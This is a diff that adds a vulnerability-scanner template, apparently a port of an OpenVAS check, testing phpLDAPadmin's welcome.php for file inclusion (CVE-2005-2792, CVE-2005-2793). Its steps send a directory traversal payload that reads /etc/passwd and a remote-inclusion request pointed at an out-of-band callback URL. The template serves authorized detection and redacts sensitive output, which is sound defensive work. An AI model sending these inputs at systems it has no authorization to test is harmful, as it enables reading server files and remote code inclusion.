@@ -1,0 +1,250 @@
+# phpLDAPadmin welcome.php custom_welcome_page file inclusion —
+# CVE-2005-2792 (directory traversal / local file read) and
+# CVE-2005-2793 (remote file inclusion)
+#
+# phpLDAPadmin 0.9.6 to 0.9.7-alpha5 welcome.php does
+#     include './common.php';
+#     include './header.php';
+#     if ( isset($custom_welcome_page) && $custom_welcome_page ) {
+#         include_once $custom_welcome_page;
+#     } else { ...welcome page... }
+# $custom_welcome_page is never set by the script, so under PHP
+# register_globals the request parameter of that name is passed to
+# include_once(): a local path prints any file the web server can read
+# (CVE-2005-2792), and an http:// URL makes PHP fetch and run remote code
+# when allow_url_fopen is on (CVE-2005-2793). 0.9.7 removed the branch.
+# header.php prints the XHTML head (<title>phpLDAPadmin</title>) BEFORE the
+# include, so the included file follows the page head in the reply.
+#
+# Detection:
+#   1. GET <dir>/welcome.php?custom_welcome_page=../../../../../../../../etc/passwd
+#      and match root's passwd line in the body (read-only, QoD 75), gated on
+#      the phpLDAPadmin page head in the same reply.
+#   2. Control: the same request for an absent random file must come back
+#      without any passwd line (fail-closed: no control reply, no finding).
+#   3. With OOB enabled, on a phpLDAPadmin page: custom_welcome_page=<OOB URL>
+#      and wait for the OOB HTTP callback — proves the remote inclusion
+#      (CVE-2005-2793, QoD 97). The OOB server's reply holds no PHP code, so
+#      nothing runs on the target.
+#
+# Improvements over the source NASL:
+#   - The NASL only tries the location its product detection found; the feed
+#     also walks the usual install paths (/, /phpldapadmin, /phpLDAPadmin,
+#     /ldapadmin) on its own.
+#   - The finding requires the phpLDAPadmin page head in the same reply, so a
+#     generic file-serving responder is not reported as this CVE.
+#   - Absent-file control (blanket responders / honeypots keyed on
+#     "etc/passwd" are not reported).
+#   - The passwd regex also accepts a line glued to the page head ("...>root:"),
+#     and root's password field is redacted before it reaches the finding.
+#   - The remote-inclusion half (CVE-2005-2793), which the NASL does not test,
+#     is proven with an OOB callback.
+#
+# Ported from OpenVAS/Greenbone NVT 2020/phpldapadmin/gb_phpldapadmin_mult_vuln_aug05.nasl
+# (OID 1.3.6.1.4.1.25623.1.0.117012, GPL-2.0-only). Vulnerable code checked in
+# the upstream history (github.com/leenooks/phpLDAPadmin, tags RELEASE-0.9.6c
+# vulnerable, RELEASE-0.9.7 fixed).
+uid: 8900d5aa-701e-4b07-9676-51d132307e3e
+name: "phpLDAPadmin welcome.php custom_welcome_page File Inclusion (CVE-2005-2792, CVE-2005-2793)"
+description: |
+  Tests phpLDAPadmin 0.9.6 to 0.9.7-alpha5 for the file inclusion in
+  welcome.php, reachable without authentication when PHP register_globals is
+  enabled. The feed requests welcome.php with the custom_welcome_page
+  parameter set to a relative path to /etc/passwd, under the web root and the
+  usual /phpldapadmin, /phpLDAPadmin and /ldapadmin install paths. When the
+  reply carries the phpLDAPadmin page head followed by the content of
+  /etc/passwd, the page included the chosen file (directory traversal,
+  CVE-2005-2792). A control request for an absent random file must not
+  return any passwd line, so a server that serves the same content on every
+  request is not reported. When out-of-band detection is enabled, the feed
+  also points custom_welcome_page at the noctis callback URL: a callback from
+  the target proves that it fetches and includes remote files (remote file
+  inclusion, CVE-2005-2793). Only a world-readable system file is read, the
+  callback reply holds no code, and root's password field is redacted from
+  the evidence.
+cves: [CVE-2005-2792, CVE-2005-2793]
+cvss: 7.5
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [phpldapadmin, lfi, rfi, file-inclusion, path-traversal, file-read, register-globals, php]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2005-2792"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2005-2793"
+  - "https://github.com/leenooks/phpLDAPadmin/blob/RELEASE-0.9.6c/welcome.php"
+  # OpenVAS/Greenbone NASL 2020/phpldapadmin/gb_phpldapadmin_mult_vuln_aug05.nasl (GPL-2.0-only)
+
+steps:
+  # ── Results kept across the install-dir loop ─────────────────────────────
+  - id: init-pla-found
+    action: set_var
+    var_name: pla_found
+    var_value: false
+
+  - id: init-pla-dir
+    action: set_var
+    var_name: pla_dir
+    var_value: ""
+
+  - id: init-lfi-proof
+    action: set_var
+    var_name: lfi_proof
+    var_value: ""
+
+  # ── Loop group: every following step up to the OOB wait runs once per
+  # install dir, until the first dir that answers with the phpLDAPadmin page.
+  # Each pass resets the values it reads, so nothing is left over from the
+  # previous dir.
+  - id: init-passwd-r
+    action: set_var
+    var_name: passwd_r
+    var_value: {status: 0, body: ""}
+    loop:
+      var: dir
+      over: ["", "/phpldapadmin", "/phpLDAPadmin", "/ldapadmin"]
+
+  - id: init-pla-page
+    action: set_var
+    var_name: pla_page
+    var_value: false
+
+  - id: init-lin-proof
+    action: set_var
+    var_name: lin_proof
+    var_value: ""
+
+  - id: init-ctrl-r
+    action: set_var
+    var_name: ctrl_r
+    var_value: {status: 0, body: ""}
+
+  - id: init-ctrl-hit
+    action: set_var
+    var_name: ctrl_hit
+    var_value: false
+
+  # ── Local file read: /etc/passwd ─────────────────────────────────────────
+  - id: read-passwd
+    action: http_request
+    method: GET
+    path: "{{dir}}/welcome.php?custom_welcome_page=../../../../../../../../etc/passwd"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: "pla_found == false"
+    store_as: passwd_r
+
+  # header.php prints the page head before the include: product gate.
+  - id: pla-page
+    action: script
+    code: |
+      type_of(passwd_r.body) == "string" && passwd_r.body.contains("<title>phpLDAPadmin</title>")
+    store_as: pla_page
+
+  - id: pla-dir
+    action: script
+    code: "dir"
+    condition: "pla_page"
+    store_as: pla_dir
+
+  # No on_match: the raw body (root's password field) must not become evidence.
+  - id: passwd-content
+    action: match
+    source: passwd_r.body
+    pattern: "(?m)(?:^|>)root:[^:\\r\\n<>]*:0:([01]):([^:\\r\\n<>]*:[^:\\r\\n<>]*:[^:\\r\\n<>]*)\\r?$"
+    condition: "pla_page"
+    store_as: passwd_m
+
+  - id: passwd-redact
+    action: script
+    code: |
+      if pla_page && passwd_m.matched && passwd_m.captures.len() > 1 {
+        "root:<redacted>:0:" + passwd_m.captures[0] + ":" + passwd_m.captures[1]
+      } else { "" }
+    condition: "pla_page"
+    store_as: lin_proof
+
+  # ── Control: same parameter, absent random file — must NOT carry passwd ──
+  # The absent name still contains etc/passwd, so a honeypot that keys a fake
+  # file on that substring answers it too.
+  - id: control
+    action: http_request
+    method: GET
+    path: "{{dir}}/welcome.php?custom_welcome_page=../../../../../../../../etc/passwd.noctis-absent-{{oob_token}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 10
+    condition: 'pla_page && lin_proof != ""'
+    store_as: ctrl_r
+
+  - id: control-content
+    action: match
+    source: ctrl_r.body
+    pattern: "(?m)(?:^|>)root:[^:\\r\\n<>]*:0:[01]:"
+    condition: 'pla_page && lin_proof != ""'
+    on_match:
+      set_vars:
+        ctrl_hit: true
+
+  # Proof kept only when the control answered and stayed clean (fail-closed).
+  - id: lfi-verdict
+    action: script
+    code: "lin_proof"
+    condition: 'pla_page && lin_proof != "" && ctrl_r.status != 0 && ctrl_hit == false'
+    store_as: lfi_proof
+
+  - id: pla-found
+    action: set_var
+    var_name: pla_found
+    var_value: true
+    condition: "pla_page"
+
+  # ── Remote file inclusion: OOB callback (CVE-2005-2793) ──────────────────
+  # Sent once, to the dir that answered with the phpLDAPadmin page.
+  - id: rfi-oob
+    action: http_request
+    method: GET
+    path: "{{pla_dir}}/welcome.php?custom_welcome_page={{oob_url}}"
+    port: "{{port}}"
+    tls_insecure: true
+    follow_redirects: false
+    timeout_secs: 15
+    condition: "oob_enabled && pla_found"
+    store_as: rfi_r
+
+  - id: rfi-oob-wait
+    action: wait_oob
+    oob_timeout_secs: 20
+    condition: "oob_enabled && pla_found"
+    on_success:
+      finding:
+        cves: [CVE-2005-2793]
+        title: "phpLDAPadmin welcome.php custom_welcome_page Remote File Inclusion (CVE-2005-2793)"
+        description: "An unauthenticated request to welcome.php with custom_welcome_page set to the noctis callback URL made the server fetch that URL: the page passes the parameter to include_once(), so an attacker can make it fetch and run PHP code from a server they control."
+        remediation: "Upgrade phpLDAPadmin to 0.9.7 or later, and disable PHP register_globals and allow_url_fopen."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "OOB HTTP callback received after GET {{pla_dir}}/welcome.php?custom_welcome_page=<OOB URL> (remote file inclusion)"
+      stop: true
+
+  # ── Finding: local file read (control answered and stayed clean) ─────────
+  - id: report-passwd
+    action: match
+    source: lfi_proof
+    pattern: "^root:<redacted>:0:[01]:"
+    condition: "pla_found"
+    on_match:
+      finding:
+        cves: [CVE-2005-2792]
+        title: "phpLDAPadmin welcome.php custom_welcome_page Directory Traversal (CVE-2005-2792)"
+        description: "An unauthenticated request to welcome.php with custom_welcome_page set to a relative path to /etc/passwd returned the phpLDAPadmin page followed by the content of /etc/passwd, while the same request for an absent file did not: the page includes any file the web server can read."
+        remediation: "Upgrade phpLDAPadmin to 0.9.7 or later, and disable PHP register_globals."
+        confidence_delta: 0.55
+        qod: 75
+        evidence: "{{pla_dir}}/welcome.php?custom_welcome_page=../../../../../../../../etc/passwd returned /etc/passwd; control for an absent file returned no file content ({{lfi_proof}})"
+      stop: true
